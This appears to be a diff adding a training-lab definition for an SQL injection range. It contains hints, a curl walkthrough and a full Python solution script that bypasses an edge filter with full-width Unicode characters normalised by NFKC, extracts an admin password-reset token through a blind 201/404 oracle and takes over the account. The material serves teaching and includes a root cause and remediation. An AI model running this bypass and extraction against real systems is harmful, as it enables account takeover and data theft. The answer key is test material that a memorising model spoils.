@@ -1,0 +1,309 @@
+# REST-VH-01 — Price-drop alerts behind the edge rules
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}. The solution script is labs/REST-VH-01/solve.py, shown as the walkthrough's last step.
+id: REST-VH-01
+order: 49
+title: Price-drop alerts behind the edge rules
+category: rest-api
+technique: blind
+techniques:
+- blind
+api: rest
+difficulty: Very Hard
+engine: mysql
+optional: false
+cwe:
+- CWE-89
+- CWE-180
+summary: Two layers of input checks in front of a Boolean oracle that only says 201 or 404.
+scenario: The apps let customers watch a product for a price drop. After a penetration test the team put an edge rule set
+  in front of the API (quotes, comments, separators and SQL keywords in the request body are blocked) and added a SKU check
+  that refuses every ASCII character but letters, digits and hyphens. Phone keyboards in some markets send full-width characters,
+  so the handler normalises the SKU at the end.
+objective: Sign in to the shop as <code>administrator</code>. There is a pending password reset for that account; its token
+  (20 lowercase letters and digits) is in <code>password_resets</code> (<code>user_id = 1</code>). Recover it, open <code>/account/reset-password?token=…</code>,
+  choose a new password and sign in.
+application:
+  feature: api.alerts.price_drop
+  feature_name: Mobile API price-drop alerts
+  route: POST /api/v2/alerts/price-drop
+  parameter: sku (JSON body), normalised with NFKC after the edge rules and the SKU check
+  query_context: String literal in WHERE sku = '…' AND is_released = 1; answer 201 or 404 only
+  verbose_errors: false
+  entry_point: /api/openapi.json
+completion:
+  validator: admin_session
+  condition: An authenticated session exists in this lab instance for the administrator account.
+  evidence: The shop's sign-in handler records which account a new session belongs to; a session for administrator in this
+    lab instance completes the lab.
+prerequisites:
+- curl, or Burp Suite with the traffic of the tab the Launch button opened, and Python 3 for the script.
+- BLD-01 (Boolean blind extraction) and REST-01 help.
+learning_objectives:
+- Tell where a defence reads the input from (raw body, parsed value, normalised value) and find the gap between them.
+- Use Unicode compatibility normalisation (NFKC) to turn harmless characters into SQL after validation.
+- Extract a secret through a two-state oracle with a binary search.
+accounts:
+- username: casey.morgan
+  password: NexaShop!24
+  role: Customer (your account)
+  you: true
+- username: administrator
+  password: unknown — random per reset
+  role: Target account
+  you: false
+hints:
+- 'Every rejection says which layer refused you: <code>403 request_blocked</code> with a rule id is the edge, <code>422
+  invalid_sku</code> is the handler. They do not read the same string.'
+- A SKU typed on a full-width keyboard (<code>ＡＵＤ－１００１３</code>) still finds the product. Ask yourself when the handler turns
+  it back into ASCII.
+- 'NFKC maps U+FF01 to U+FF5E onto <code>!</code> to <code>~</code> and U+3000 onto a space, after both checks. The answer
+  is only 201 (found) or 404 (not found): ask true or false questions.'
+solution:
+  walkthrough:
+  - text: 'Launch the lab and copy the shop tab''s <code>nexamart_session</code> cookie. Every request below sends it: without
+      it the shop answers from the live store, not your lab.'
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: Sign in as <code>casey.morgan</code> / <code>NexaShop!24</code> in the launched tab and copy the API key from
+      the account page (<code>/account</code>, "API key"). It is the bearer token of the mobile API.
+    code: K='nxk_42_<from the account page>'
+  - text: The OpenAPI document lists <code>POST /alerts/price-drop</code>. A released SKU answers 201, an unknown one 404.
+      A quote anywhere in the body is blocked by the edge (rule 942100); written as the JSON escape <code>\u0027</code>
+      it passes the edge but is an ASCII quote again after parsing, and the SKU check refuses it (422).
+    code: |-
+      A="$SHOP/api/v2/alerts/price-drop"; H='Content-Type: application/json; charset=utf-8'
+      curl -s -b "$C" -H "Authorization: Bearer $K" -H "$H" "$A" -d '{"sku":"AUD-10013"}'      # 201 watching
+      curl -s -b "$C" -H "Authorization: Bearer $K" -H "$H" "$A" -d "{\"sku\":\"AUD-10013'\"}"    # 403 rule 942100
+      curl -s -b "$C" -H "Authorization: Bearer $K" -H "$H" "$A" -d '{"sku":"AUD-10013\u0027"}' # 422 invalid_sku
+  - text: 'The SKU check only refuses ASCII. The same SKU in full-width characters is found (201): the handler normalises
+      it with NFKC <em>after</em> both checks. Write a small helper that maps ASCII <code>!</code>…<code>~</code> to U+FF01…U+FF5E
+      and spaces to U+3000, and send raw UTF-8.'
+    code: |-
+      fw() { python3 -c 'import sys; print("".join("\u3000" if c == " " else chr(ord(c)+0xFEE0) if "!" <= c <= "~" else c for c in sys.argv[1]))' "$1"; }
+      ask() { curl -s -o /dev/null -w '%{http_code}\n' -b "$C" -H "Authorization: Bearer $K" -H "$H" "$A" --data-binary "{\"sku\":\"$(fw "$1")\"}"; }
+      ask "AUD-10013' AND '1'='1"   # 201
+      ask "AUD-10013' AND '1'='2"   # 404
+  - text: Ask about the token one character at a time. Tokens are lowercase letters and digits, so a binary search needs
+      5 or 6 requests per character, about 120 in all.
+    code: ask "AUD-10013' AND ASCII(SUBSTRING((SELECT token FROM password_resets WHERE user_id=1),1,1))>109 AND '1'='1"
+  - text: Open <code>/account/reset-password?token=…</code> in the launched tab with the token, choose a new password and
+      sign in as <code>administrator</code>. Solved.
+  - text: The complete solution script (<code>labs/REST-VH-01/solve.py</code>, standard library only). It repeats every
+      step above against the launched lab and prints what it recovered.
+    code: |
+      #!/usr/bin/env python3
+      """REST-VH-01: Price-drop alerts behind the edge rules. Complete solution script.
+
+      Recovers the administrator's reset token through the mobile API's price-drop alerts. The edge rules read the
+      raw body and the SKU check allows no ASCII punctuation, but both run before the SKU is NFKC-normalised: full-
+      width characters pass them and become quotes, spaces and SQL afterwards. The only answer is 201 or 404.
+
+      Usage: python3 solve.py --shop http://127.0.0.1:8380 --cookie '<nexamart_session of the launched tab>'
+
+      Standard library only, no internet needed; runs in under a minute.
+      """
+      import argparse
+      import http.cookies
+      import json
+      import re
+      import sys
+      import time
+      import urllib.error
+      import urllib.parse
+      import urllib.request
+
+      LEARNER = ("casey.morgan", "NexaShop!24")
+      NEW_PASSWORD = "Takeover-Pass-2024!"
+      TOKEN_ALPHABET = "0123456789abcdefghijklmnopqrstuvwxyz"  # reset tokens: 20 lowercase letters and digits
+
+
+      class Failed(Exception):
+          """A step did not answer as the vulnerable build does (for example on the patched build)."""
+
+
+      class _NoRedirect(urllib.request.HTTPRedirectHandler):
+          def redirect_request(self, *args, **kwargs):
+              return None
+
+
+      class Shop:
+          """A small HTTP client for the shop: keeps its cookies and does not follow redirects."""
+
+          def __init__(self, base: str, cookie: str):
+              self.base = base.rstrip("/")
+              self.cookies = {"nexamart_session": cookie}
+              self.opener = urllib.request.build_opener(_NoRedirect)
+
+          def request(self, method, path, body=None, headers=None):
+              headers = dict(headers or {})
+              headers["Cookie"] = "; ".join(f"{k}={v}" for k, v in self.cookies.items())
+              if isinstance(body, str):
+                  body = body.encode("utf-8")
+              req = urllib.request.Request(self.base + path, data=body, headers=headers, method=method)
+              try:
+                  with self.opener.open(req, timeout=60) as r:
+                      status, hdrs, data = r.status, r.headers, r.read()
+              except urllib.error.HTTPError as e:
+                  status, hdrs, data = e.code, e.headers, e.read()
+              for raw in hdrs.get_all("Set-Cookie") or []:
+                  jar = http.cookies.SimpleCookie()
+                  jar.load(raw)
+                  self.cookies.update({name: morsel.value for name, morsel in jar.items()})
+              return status, {k.lower(): v for k, v in hdrs.items()}, data.decode("utf-8", "replace")
+
+
+      def call(shop, method, path, key=None, body=None, headers=None):
+          """One API request; JSON bodies are encoded here. Returns (status, headers, parsed JSON or None, text)."""
+          headers = dict(headers or {})
+          if key:
+              headers["Authorization"] = f"Bearer {key}"
+          if body is not None and not isinstance(body, (str, bytes)):
+              body = json.dumps(body)
+              headers.setdefault("Content-Type", "application/json")
+          status, hdrs, text = shop.request(method, path, body, headers)
+          try:
+              data = json.loads(text)
+          except ValueError:
+              data = None
+          return status, hdrs, data, text
+
+
+      def post_form(shop, path, fields, page=None):
+          status, _, html = shop.request("GET", page or path)
+          m = re.search(r'name="csrf_token" value="([^"]+)"', html)
+          if not m:
+              raise Failed(f"no form on {page or path} (HTTP {status})")
+          body = urllib.parse.urlencode(dict(fields, csrf_token=m.group(1)))
+          return shop.request("POST", path, body, {"Content-Type": "application/x-www-form-urlencoded"})
+
+
+      def sign_in(shop, username, password):
+          status, headers, _ = post_form(shop, "/account/login", {"username": username, "password": password})
+          if status != 302:
+              raise Failed(f"could not sign in as {username}")
+          return headers.get("location", "")
+
+
+      def api_key(shop):
+          """The signed-in account's API key, from the account page."""
+          _, _, html = shop.request("GET", "/account")
+          m = re.search(r'value="(nxk_[0-9]+_[0-9a-f]{24})"', html)
+          if not m:
+              raise Failed("no API key on the account page")
+          return m.group(1)
+
+
+      def bisect(oracle, alphabet=TOKEN_ALPHABET, length=20):
+          """Read a secret one character at a time; oracle(position, code) answers: is that character's code > code?"""
+          out = ""
+          for pos in range(1, length + 1):
+              lo, hi = 0, len(alphabet) - 1
+              while lo < hi:
+                  mid = (lo + hi) // 2
+                  if oracle(pos, ord(alphabet[mid])):
+                      lo = mid + 1
+                  else:
+                      hi = mid
+              out += alphabet[lo]
+              print(f"  {pos:2d}/{length} {out}", file=sys.stderr)
+          return out
+
+
+      def take_over(shop, token):
+          """Use the reset token, choose a new password and sign in as administrator."""
+          page = f"/account/reset-password?token={token}"
+          if 'name="confirm"' not in shop.request("GET", page)[2]:
+              raise Failed(f"the reset page rejected the token {token!r}")
+          status, _, _ = post_form(shop, "/account/reset-password",
+                                   {"token": token, "password": NEW_PASSWORD, "confirm": NEW_PASSWORD}, page=page)
+          if status != 302:
+              raise Failed("the new password was not accepted")
+          if "/admin" not in sign_in(shop, "administrator", NEW_PASSWORD):
+              raise Failed("signed in, but not to the back office")
+
+
+      def main(solve):
+          parser = argparse.ArgumentParser(description=__doc__.splitlines()[0])
+          parser.add_argument("--shop", default="http://127.0.0.1:8380", help="the shop's URL (default: %(default)s)")
+          parser.add_argument("--cookie", required=True, help="the nexamart_session cookie of the tab the lab opened")
+          parser.add_argument("--collab", default="", help="your collaborator domain, from the lab page (out-of-band labs)")
+          args = parser.parse_args()
+          started = time.monotonic()
+          try:
+              result = solve(Shop(args.shop, args.cookie), args)
+          except Failed as exc:
+              sys.exit(f"Failed: {exc}")
+          print(f"Done in {time.monotonic() - started:.0f} s: {result}")
+
+
+      ALERTS = "/api/v2/alerts/price-drop"
+      SKU = "AUD-10013"  # any released SKU
+
+
+      def fullwidth(text):
+          """ASCII ! to ~ become U+FF01 to U+FF5E and a space becomes U+3000: NFKC maps them back."""
+          return "".join("\u3000" if ch == " " else chr(ord(ch) + 0xFEE0) if "!" <= ch <= "~" else ch for ch in text)
+
+
+      def solve(shop, args):
+          sign_in(shop, *LEARNER)
+          key = api_key(shop)
+
+          def alert(sku):
+              body = json.dumps({"sku": sku}, ensure_ascii=False)  # raw UTF-8, as a phone keyboard sends it
+              status, _, data, _ = call(shop, "POST", ALERTS, key, body, {"Content-Type": "application/json; charset=utf-8"})
+              return status, data
+
+          # 1. The defences: the edge blocks a quote in the raw body, an escaped quote fails the SKU check.
+          print("quote in the body:", alert(SKU + "'")[0], "| \\u0027 escape:",
+                call(shop, "POST", ALERTS, key, '{"sku": "AUD-10013\\u0027"}')[0], file=sys.stderr)
+          # 2. Full-width characters pass both and are normalised afterwards.
+          if alert(fullwidth(SKU))[0] != 201:
+              raise Failed("a full-width SKU is not matched")
+          if alert(fullwidth(f"{SKU}' AND '1'='1"))[0] != 201 or alert(fullwidth(f"{SKU}' AND '1'='2"))[0] != 404:
+              raise Failed("the normalised SKU is not concatenated (201 for true, 404 for false)")
+
+          # 3. A Boolean oracle on the token, read by binary search (about 120 requests).
+          def oracle(pos, code):
+              sql = f"{SKU}' AND ASCII(SUBSTRING((SELECT token FROM password_resets WHERE user_id=1),{pos},1))>{code} AND '1'='1"
+              return alert(fullwidth(sql))[0] == 201
+
+          token = bisect(oracle)
+          take_over(shop, token)
+          return f"reset token {token}; signed in as administrator"
+
+
+      if __name__ == "__main__":
+          main(solve)
+source_to_sink:
+- 'Source: the sku member of the JSON body — sent to POST /api/v2/alerts/price-drop.'
+- 'Feature: Mobile API price-drop alerts.'
+- 'Defences: the edge rule set (hard_common.BODY_RULES) reads the raw body; the handler refuses ASCII characters other than
+  letters, digits and hyphens; then it applies unicodedata.normalize(''NFKC'') and checks the length.'
+- While this lab runs in vulnerable mode the handler dispatches to alert_product() in vulnerable/api_rest_hard.py; otherwise
+  the parameterised alert_product() in repositories/api_hard.py runs.
+- 'Sink: the value is concatenated into the SQL text (WHERE sku = ''…'' AND is_released = 1) and executed by Database.raw()
+  on MySQL 8, as this lab''s own least-privilege account.'
+- 'Observed: only whether a released product matched (201) or not (404); errors also answer 404.'
+root_cause: 'The checks run on one string and the query uses another: validation happens before normalisation, so full-width
+  characters that are harmless when checked become quotes, spaces and SQL after NFKC. The value is then concatenated into
+  the query.'
+remediation: The secure build binds the SKU as a parameter, so the normalised text is only ever compared with SKUs. Normalise
+  first and validate the normalised value; treat edge rule sets as monitoring, not as the control that stops injection.
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the MySQL 8 template, creates
+    a new least-privilege account and writes newly randomised secrets (the reset token, the staff coupon, the integration
+    keys and Dana Whitfield's contact details). The instance's generation number goes up, so any shop session still bound
+    to the old instance is signed out, and everything the chain stored (addresses, saved reports, webhooks, returns, alerts)
+    is gone. Your progress record (solved before, hints, solution viewed) is kept.
+code:
+  vulnerability: NXV-REST-VH-01
+  vulnerable: nexamart.storefront.vulnerable.api_rest_hard.alert_product
+  secure: nexamart.storefront.repositories.api_hard.alert_product
+  solution_script: labs/REST-VH-01/solve.py
+regression_test: tests/test_labs.py::test_lab_is_exploitable_and_validated and ::test_secure_version_blocks_the_exploit
+  (solve.py in process), tests/test_hard_gateway.py (solve.py through the gateway)
